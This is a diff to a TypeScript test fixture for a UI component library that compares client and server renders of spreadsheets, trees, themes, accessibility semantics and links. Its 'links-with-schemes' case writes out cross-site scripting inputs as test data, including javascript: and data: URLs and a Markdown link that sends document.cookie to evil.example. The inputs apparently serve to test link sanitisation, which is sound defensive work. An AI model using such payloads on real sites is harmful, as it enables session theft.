@@ -430,24 +929,23 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         { pinnedRows: 1, canRequestFocus: false },
       ),
     ),
-    spreadsheet: still(
-      (() => {
-        const sheet = new SheetController(30, 6);
-        sheet.document.setCell(new CellRef(0, 0), 'Ledger');
-        sheet.document.setCell(new CellRef(1, 1), '42');
-        sheet.selection = new SheetRange(new CellRef(1, 1), new CellRef(2, 2));
-        return new Spreadsheet(sheet, { width: SizeValue.fill, height: SizeValue.fixed(240) });
-      })(),
-    ),
+    spreadsheet: still(spreadsheet()),
     'spreadsheet-editing': still(new Spreadsheet(editing(), { width: SizeValue.fill, height: SizeValue.fixed(240) })),
+    // Two spreadsheets on one page, two tables with no label, two group table views with none and two grids of
+    // one label (the same month twice), each owning its own cells (#1115, #1426).
+    'two-spreadsheets': still(column(8, spreadsheet(), spreadsheet())),
+    'two-unlabelled-tables': still(column(8, unlabelled(), unlabelled())),
+    'two-unlabelled-group-tables': still(column(8, unlabelledGroup(), unlabelledGroup())),
+    'two-calendars': still(column(8, new Calendar(dateOnly(2026, 7, 17)), new Calendar(dateOnly(2026, 7, 17)))),
     'formula-bar': still(new FormulaBar(editing())),
     'name-box': still(new NameBox(editing())),
+    'name-box-invalid': still(new NameBox(namedNothing())),
     'status-bar': still(new StatusBar(summing())),
     'status-bar-general': still(new StatusBar(summing('123456789012', '1', '2'))),
     'status-bar-small': still(new StatusBar(summing('0.0000000001', '-0.0000000003', 'text'))),
     'popover-closed': still(
       new Popover(
-        new Button('Info'),
+        new Button(VisualNode.fromString('Info')),
         new Text('the content', 'bodyM', photonTheme.textPrimary),
         false,
       ),
@@ -455,16 +953,213 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     'drawer-open': still(new Drawer(new Text('side', 'bodyM', photonTheme.textPrimary), true)),
     accordion: still(
       new Accordion([
-        Object.assign(new AccordionItem('First'), { content: new Text('one', 'bodyM', photonTheme.textPrimary) }),
-        Object.assign(new AccordionItem('Second'), { content: new Text('two', 'bodyM', photonTheme.textPrimary) }),
+        Object.assign(new AccordionItem(VisualNode.fromString('First')), { content: new Text('one', 'bodyM', photonTheme.textPrimary) }),
+        Object.assign(new AccordionItem(VisualNode.fromString('Second')), { content: new Text('two', 'bodyM', photonTheme.textPrimary) }),
       ]),
     ),
     'select-opens': { node: new Select(['alpha', 'beta', 'gamma'], 0), presses: [0] },
+    'select-grouped-opens': {
+      node: new Select(['Lisboa'], 0, null, null, [new OptionGroup('A seguir', ['Braga', 'Faro'])]),
+      presses: [0],
+    },
+    'merge-a-checkbox-and-its-description': still(
+      new MergeSemantics(
+        line(false, new Checkbox(true, null, VisualNode.fromString('Agree')), new Text('to the terms', 'bodyM', photonTheme.textPrimary)),
+      ),
+    ),
+    // A merge that is a HEADING (#1611), and the navigation's content half: the C# fixture's cases, written alike.
+    'merge-a-heading-over-a-text': still(new MergeSemantics(new Text('Inbox', 'title', photonTheme.textPrimary), 1)),
+    'merge-a-heading-over-a-row': still(
+      new MergeSemantics(
+        line(false, new Text('Acme', 'title', photonTheme.textPrimary), new Text('beta', 'caption', photonTheme.textPrimary)),
+        1,
+      ),
+    ),
+    'merge-a-heading-over-an-image': still(new MergeSemantics(new Image('/logo.png', 96, 24, 'cover', 'Acme'), 1)),
+    'merge-a-heading-keeps-a-control': still(
+      new MergeSemantics(
+        line(
+          false,
+          new Text('Inbox', 'title', photonTheme.textPrimary),
+          new Pressable(new Text('Close', 'bodyM', photonTheme.textPrimary), () => {}),
+        ),
+        2,
+      ),
+    ),
+    'app-bar-row-title': still(
+      new AppBar(line(false, new Text('Acme'), new Text('beta', 'caption')), null, [
+        new IconButton(new Icon(IconGlyph.fromIcons('search')), 'Search'),
+        new Text('Help'),
+      ]),
+    ),
+    'bottom-navigation-node-icons': still(
+      new BottomNavigation(
+        [
+          Object.assign(
+            new NavItem(new Icon(IconGlyph.fromIcons('person')), 'Home', new Icon(IconGlyph.fromIcons('heart'))),
+            { badgeCount: 2 },
+          ),
+          new NavItem(new Icon(new IconGlyph('pack', 'M1 1h3v3H1z')), 'Pack'),
+          new NavItem(new Icon(IconGlyph.fromIcons('mail'), null, photonTheme.textPrimary), 'Mail'),
+        ],
+        0,
+      ),
+    ),
+    'merge-read-content': still(
+      new MergeSemantics(
+        line(
+          false,
+          new Text('Total', 'bodyM', photonTheme.textPrimary),
+          new ExcludeSemantics(new Text('JD', 'bodyM', photonTheme.textPrimary)),
+          new Text('42 EUR', 'bodyM', photonTheme.textPrimary),
+        ),
+      ),
+    ),
+    'exclude-a-subtree': still(
+      line(
+        false,
+        new ExcludeSemantics(new Text('Decoration', 'bodyM', photonTheme.textPrimary)),
+        new Text('Shown', 'bodyM', photonTheme.textPrimary),
+      ),
+    ),
+    'exclude-not-excluding': still(
+      new ExcludeSemantics(new Text('Read', 'bodyM', photonTheme.textPrimary), { excluding: false }),
+    ),
+    'layer-titled-by-its-part': still(
+      new Overlay(
+        column(
+          8,
+          new LabelPart(new Text('Rename file', 'title', photonTheme.textPrimary)),
+          new Text('The name is shared.', 'bodyM', photonTheme.textPrimary),
+        ), true, 'Settings'),
+    ),
+    'part-outside-every-layer': still(new LabelPart(new Text('Orders', 'bodyM', photonTheme.textPrimary))),
+    'layer-titled-by-a-part-inside-a-part': still(
+      new Overlay(
+        new LabelPart(
+          line(
+            false,
+            new LabelPart(new Text('Rename', 'title', photonTheme.textPrimary)),
+            new Text('file', 'title', photonTheme.textPrimary),
+          ),
+        ),
+      ),
+    ),
+    'field-named-and-described-by-its-parts': still(
+      column(
+        8,
+        new LabelPart(new Text('Email', 'label', photonTheme.textPrimary)),
+        new TextEntry('', () => {}, null, null, false, false, 'Required'),
+        new DescriptionPart(new Text('We never share it.', 'caption', photonTheme.textPrimary)),
+      ),
+    ),
+    'group-named-by-its-part': still(
+      new Group(
+        column(
+          8,
+          new LabelPart(new Text('Shipping', 'title', photonTheme.textPrimary)),
+          new Text('Two days', 'bodyM', photonTheme.textPrimary),
+        ),
+      ),
+    ),
+    'checkbox-named-by-the-part-beside-it': still(
+      line(
+        false,
+        new Pressable(new Box(new BoxStyle({ width: 22, height: 22 })), () => {}, { role: 'checkbox', selected: true }),
+        new LabelPart(new Text('I accept', 'bodyM', photonTheme.textPrimary)),
+      ),
+    ),
+    'part-named-by-its-author': still(
+      line(
+        false,
+        new Semantics(
+          line(false, new Icon(IconGlyph.fromIcons('mail')), new Box(new BoxStyle({ width: 8, height: 8 }))),
+          { label: 'Inbox' },
+        ),
+        new Text('Shown', 'bodyM', photonTheme.textPrimary),
+      ),
+    ),
+    'part-with-no-name': still(new Semantics(new Text('Draft', 'bodyM', photonTheme.textPrimary))),
+    'merge-a-named-part': still(
+      new MergeSemantics(
+        line(
+          false,
+          new Semantics(
+            line(false, new Icon(IconGlyph.fromIcons('warning')), new Box(new BoxStyle({ width: 8, height: 8 }))),
+            { label: 'Warning' },
+          ),
+          new Text('Disk almost full', 'bodyM', photonTheme.textPrimary),
+        ),
+      ),
+    ),
+    'sortable-column': still(
+      new Sortable(
+        column(
+          0,
+          new SortableItem(new Text('a', 'bodyM', photonTheme.textPrimary), 'a'),
+          new SortableItem(new Text('b', 'bodyM', photonTheme.textPrimary), 'b'),
+        ),
+        'todo',
+        () => undefined,
+        new SortAnnouncements(
+          'Pressione Espaço & solte "já".',
+          'Took {0}.',
+          '{0} now {1}/{2} in {3}.',
+          '{0} in {1}.',
+          'Not there.',
+          'Left {0} at {1}.',
+          'Left {0} in {1}.',
+          'Back <{0}>.',
+        ),
+        null,
+        { group: 'board', onHovered: () => undefined },
+      ),
+    ),
+    // A list with a look of its own (#1602): each member it sets on its element, for the controller.
+    'sortable-styled': still(
+      new Sortable(
+        column(0, new SortableItem(new Text('a', 'bodyM', photonTheme.textPrimary), 'a')),
+        'todo',
+        () => undefined,
+        null,
+        new SortableTheme({ liftedOpacity: 0.25, copyElevation: 5, maxLean: 0 }),
+      ),
+    ),
+    'tree-opens': {
+      node: Object.assign(
+        new TreeView(
+          [
+            Object.assign(new TreeNode('src', 'src'), {
+              children: [
+                Object.assign(new TreeNode('src/App.cs', 'App.cs'), { isLeaf: true }),
+                Object.assign(new TreeNode('src/Ui.cs', 'Ui.cs'), { isLeaf: true }),
+              ],
+            }),
+            Object.assign(new TreeNode('README.md', 'README.md'), { isLeaf: true }),
+          ],
+          'src/Ui.cs',
+        ),
+        { label: 'Files' },
+      ),
+      presses: [0, 1],
+    },
+    'tree-moves': {
+      node: Object.assign(
+        new TreeView([
+          Object.assign(new TreeNode('src', 'src'), {
+            children: [Object.assign(new TreeNode('src/App.cs', 'App.cs'), { isLeaf: true })],
+          }),
+          Object.assign(new TreeNode('README.md', 'README.md'), { isLeaf: true }),
+        ]),
+        { label: 'Files', expandedKeys: ['src'], onMoved: async () => undefined },
+      ),
+      presses: [],
+    },
     'accordion-switches': {
       node: new Accordion(
         [
-          Object.assign(new AccordionItem('One'), { content: new Text('body one', 'bodyM', photonTheme.textPrimary) }),
-          Object.assign(new AccordionItem('Two'), { content: new Text('body two', 'bodyM', photonTheme.textPrimary) }),
+          Object.assign(new AccordionItem(VisualNode.fromString('One')), { content: new Text('body one', 'bodyM', photonTheme.textPrimary) }),
+          Object.assign(new AccordionItem(VisualNode.fromString('Two')), { content: new Text('body two', 'bodyM', photonTheme.textPrimary) }),
         ],
         0,
       ),
@@ -476,21 +1171,38 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
     ),
     // Driven: index 2 is the first day CELL (the two chevrons come first in tree order).
     'calendar-picks-a-day': { node: new Calendar(dateOnly(2026, 7, 17)), presses: [2] },
+    'links-with-schemes': still(
+      column(
+        8,
+        new Link('javascript:alert(1)', new Text('script', 'bodyM', photonTheme.textPrimary)),
+        new Link(' JaVa\tScRiPt:alert(1)', new Text('folded', 'bodyM', photonTheme.textPrimary)),
+        new Link('mailto:team@example.com', new Text('mail', 'bodyM', photonTheme.textPrimary)),
+        new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
+            new TextRun('data', null, false, { destination: 'data:text/html,<script>alert(1)</script>' }),
+            new TextRun('vb', null, false, { destination: 'VBSCRIPT:msgbox' }),
+            new TextRun('call', null, false, { destination: 'tel:+351210000000' }),
+            new TextRun('web', null, false, { destination: 'HTTPS://example.com' }),
+            new TextRun('here', null, false, { destination: '#top' }),
+            new TextRun('next', null, false, { destination: 'docs/next?page=2' }),
+        ]),
+        new Markdown(
+          "[click](javascript:location='//evil.example/?'+document.cookie) and [docs](https://example.com/docs)",
+        ),
+      ),
+    ),
     'links-in-portuguese': still(
       column(
         8,
         new Link('/', new Text('home', 'bodyM', photonTheme.textPrimary)),
         new Link('//cdn.example.com/x', new Text('cdn', 'bodyM', photonTheme.textPrimary)),
-        new Text('', 'bodyM', photonTheme.textPrimary, 0, {
-          spans: [
+        new Text('', 'bodyM', photonTheme.textPrimary, 0, null, false, false, null, 0, false, false, [
             new TextRun('Read the '),
             new TextRun('terms', null, false, { destination: '/terms' }),
             new TextRun(', the '),
             new TextRun('docs', null, false, { destination: 'https://example.com/docs' }),
             new TextRun(' and the '),
             new TextRun('cdn', null, false, { destination: '//cdn.example.com/x' }),
-          ],
-        }),
+        ]),
       ),
     ),
     // A ZERO WEIGHT (#680): the server raised it to 1 while this twin wrote the zero.
@@ -570,6 +1282,61 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         200,
       ),
     ),
+    // A subtree that reads right to left (C# twin, #1568).
+    'directionality-rtl': still(new Directionality('rightToLeft', startAndEnd())),
+    'directionality-ltr': still(new Directionality('leftToRight', startAndEnd())),
+    // A section that names its own faces (C# twin, #2300).
+    'theme-faces-differ': still(new Theme(section(), facedLines())),
+    'theme-faces-equal': still(new Theme({ ...photonTheme, textFamily: undefined, monoFamily: undefined } as AppTheme, facedLines())),
+    'theme-faces-nested': still(
+      new Theme(
+        section(),
+        new Theme(
+          { ...photonTheme, textFamily: new FontFamily('Newsreader'), monoFamily: new FontFamily('Victor Mono') } as AppTheme,
+          new Text('Pricing', 'bodyM', photonTheme.textPrimary),
+        ),
+      ),
+    ),
+    'theme-faces-mono-child': still(new Theme(section(), new Text('let x = 1;', 'bodyM', photonTheme.textPrimary, null, null, true))),
+    // Bridges drawn in a theme of their own (C# twin: `BridgeCases`, review of #2315).
+    'bridge-faces-differ': still(
+      new VisualNodeComponent(facedLines() as never, { ...photonTheme, monoFamily: new FontFamily('Victor Mono') } as AppTheme),
+    ),
+    'bridge-faces-equal': still(new VisualNodeComponent(facedLines() as never, { ...photonTheme } as AppTheme)),
+    'bridge-themeless-in-a-faced-document': still(
+      new InDocument(facedDocument(), new VisualNodeComponent(new Theme(facedDocument(), facedLines()) as never)),
+    ),
+    'bridge-styled-list': still(
+      new VisualNodeComponent(
+        new List([new ListItem(VisualNode.fromString('Inbox'))], true, new ListTheme({ itemHeight: 61 })) as never,
+        { ...photonTheme, monoFamily: new FontFamily('Victor Mono') } as AppTheme,
+      ),
+    ),
+    // Sections on different elements (C# twin, #2300).
+    'theme-faces-nested-apart': still(
+      new Theme(
+        section(),
+        column(
+          8,
+          new Theme(
+            { ...photonTheme, textFamily: undefined, monoFamily: undefined } as AppTheme,
+            column(8, new Text('inside', 'bodyM', photonTheme.textPrimary)),
+          ),
+          new Text('after', 'bodyM', photonTheme.textPrimary),
+          new Theme(section(), new Text('again', 'bodyM', photonTheme.textPrimary)),
+        ),
+      ),
+    ),
+    'shifted-centre': still(
+      new Stack()
+        .with(new Box(new BoxStyle({ width: 200, height: 100 })))
+        .with(
+          new Positioned(new Text('centre', 'bodyM', photonTheme.textPrimary), 8, null, null, null, {
+            startFraction: 0.5,
+            shiftX: -0.5,
+          }),
+        ),
+    ),
     'adaptive-positioned-in-stack': still(
       new Stack()
         .with(new Box(new BoxStyle({ width: 400, height: 300, background: photonTheme.surface })))
@@ -583,6 +1350,60 @@ function cases(): Record<string, { node: unknown; presses: number[] }> {
         ),
     ),
   };
+}
+
+/** A bridge rendered in a document of another theme (C# twin: `Bridged`'s `document`), the page's put back after it. */
+class InDocument {
+  constructor(
+    readonly document: AppTheme,
+    readonly bridge: VisualNodeComponent,
+  ) {}
+
+  render(): HtmlNode {
+    setPhotonTheme(this.document);
+    try {
+      return this.bridge.render();
+    } finally {
+      setPhotonTheme(photonTheme);
+    }
+  }
+}
+
+/** A document whose text face is its own (C# twin: `FacedDocument`). */
+function facedDocument(): AppTheme {
+  return { ...photonTheme, textFamily: new FontFamily('Atkinson Hyperlegible Next') } as AppTheme;
+}
+
+/** The section the face cases place, Photon's theme with its own faces (C# twin: `SubtreeFacesTheme.Section`). */
+function section(): AppTheme {
+  return { ...photonTheme, textFamily: new FontFamily('Fraunces'), monoFamily: new FontFamily('Victor Mono') } as AppTheme;
+}
+
+/** A paragraph and a line of code (C# twin: `FacedLines`). */
+function facedLines(): Column {
+  const lines = new Column(8);
+  lines.add(new Text('Pricing', 'bodyM', photonTheme.textPrimary) as never);
+  lines.add(new Text('let x = 1;', 'bodyM', photonTheme.textPrimary, null, null, true) as never);
+  return lines;
+}
+
+/** The stack of the directionality cases (C# twin: `StartAndEnd`). */
+function startAndEnd(): Stack {
+  return new Stack()
+    .with(
+      new Box(
+        new BoxStyle({
+          width: 200,
+          height: 100,
+          padding: new EdgeInsets(24, 8, 8, 4),
+          borderWidth: 2,
+          borderColor: photonTheme.border,
+          borderSides: 8, // BorderSides.Start
+        }),
+        new Box(new BoxStyle({ width: 40, height: 40, padding: new EdgeInsets(8, 4, 8, 4) })),
+      ),
+    )
+    .with(new Positioned(new Text('start', 'bodyM', photonTheme.textPrimary), 8, null, null, 16));
 }
 
 /**
@@ -680,14 +1501,16 @@ function frames(node: unknown, presses: number[]): unknown[] {
  * Handlers `lowerTextEntry` attaches to the entry ELEMENT itself, which SSR never emits: it says
  * it produces "identical DOM to the C# SSR realizer, plus the client-only handlers", because the
  * server sends markup and the client attaches behaviour. C# attaches none of these, so there is no
- * matching filter on that side — the asymmetry is the point.
+ * matching filter on that side — the asymmetry is the point. Typing (`input`) is not among them: the
+ * server declares it with nothing to run, so an entry the twin stops wiring fails here (#1985).
  *
  * Scoped to the entry's own tag on purpose. Other components attach the same NAMES for their own
  * reasons — a table viewport listens for keydown — and filtering globally would hide a real
  * regression the day one of those joins the fixture. The spreadsheet's door is a textarea, an entry
- * of this kind: its keydown, clipboard trio and focus are the client's alone too.
+ * of this kind: its keydown, clipboard trio and focus are the client's alone too, and so is its answer to
+ * the question the client's shortcut controller asks before a binding fires (TAKES_KEY_FIRST, #1181).
  */
-const CLIENT_ONLY_EVENTS = new Set(['focus', 'blur', 'input', 'keydown', 'paste', 'cut', 'copy']);
+const CLIENT_ONLY_EVENTS = new Set(['focus', 'blur', 'keydown', 'paste', 'cut', 'copy', TAKES_KEY_FIRST]);
 const ENTRY_TAGS = new Set(['input', 'textarea']);
 
 function canonical(node: HtmlNode): unknown {
@@ -700,20 +1523,28 @@ function canonical(node: HtmlNode): unknown {
     // its cells by theirs to walk the Tab order row by row.
     // A sheet's and a code surface's are a fourth and a fifth: a focus request and a reveal find the surface
     // by it after the render. A gliding mark's is a sixth: the table's after-pass finds the mark it glides
-    // by it, and the server's first pass has nothing to glide from.
+    // by it, and the server's first pass has nothing to glide from. A focus-scoped shortcut's scope is
+    // a seventh (#1530, the first case here with one): its value is the shortcut's position id in the
+    // client's frame, which lowerShortcut stamps for the same reason ("only the client stamps it"). A
+    // layout builder's box is an eighth: the pass's commit measures the box by it (#1555), and the server
+    // has no room to measure. An animated builder's wrapper is a ninth (#1559): a frame finds the wrapper by it
+    // to draw the child again, and the server draws once.
     if (key === 'data-eq-scroll' || key === 'data-eq-inview' || key === 'data-eq-table' || key === 'data-eq-cell'
-      || key === 'data-eq-sheet' || key === 'data-eq-code' || key === 'data-eq-glide')
+      || key === 'data-eq-sheet' || key === 'data-eq-code' || key === 'data-eq-glide'
+      || key === 'data-eq-focus-scope' || key === 'data-eq-layout-builder' || key === 'data-eq-animated-builder')
       continue;
     const value = node.attributes[key];
     if (value !== undefined && value !== null) attrs[key] = normalize(key, value);
   }
   const result: Record<string, unknown> = { tag: node.tag };
-  // A code surface's door is keyed by the surface's PATH (#1012), so the reconciler keeps the one
-  // element the keyboard is in whatever carets and notes stand around it: a path, like the surface's
-  // own data-eq-code above, that only the client has. The server lowers no paths and writes none.
-  const pathKeyedDoor = node.tag === 'textarea' && node.attributes?.['class'] === 'eq-code-input'
-    && typeof node.key === 'string' && node.key.endsWith('/input');
-  if (node.key !== undefined && node.key !== null && !pathKeyedDoor) result.key = node.key;
+  // A code surface's door is keyed by the surface's position id (#1012, #1454), so the reconciler
+  // keeps the one element the keyboard is in whatever carets and notes stand around it: an id, like
+  // the surface's own data-eq-code above, that only the client has. The server writes none. Its
+  // description twin is keyed beside it for the same reason (#1078).
+  const idKeyedDoor = typeof node.key === 'string'
+    && ((node.tag === 'textarea' && node.attributes?.['class'] === 'eq-code-input' && node.key.endsWith('/input'))
+      || (node.tag === 'span' && node.attributes?.['class'] === 'eq-desc' && node.key.endsWith('/description')));
+  if (node.key !== undefined && node.key !== null && !idKeyedDoor) result.key = node.key;
   if (node.textContent !== undefined && node.textContent !== null) result.text = node.textContent;
   result.attrs = attrs;
   const entry = ENTRY_TAGS.has(node.tag);
@@ -724,7 +1555,9 @@ function canonical(node: HtmlNode): unknown {
   const scrollView = 'data-eq-scroll' in (node.attributes ?? {});
   result.events = Object.keys(node.events ?? {})
     .filter(
-      (name) => !(entry && CLIENT_ONLY_EVENTS.has(name)) && !(scrollView && name === 'scroll'),
+      (name) =>
+        !(entry && CLIENT_ONLY_EVENTS.has(name)) &&
+        !(scrollView && name === 'scroll'),
     )
     .sort();
   result.children = (node.children ?? []).map(canonical);
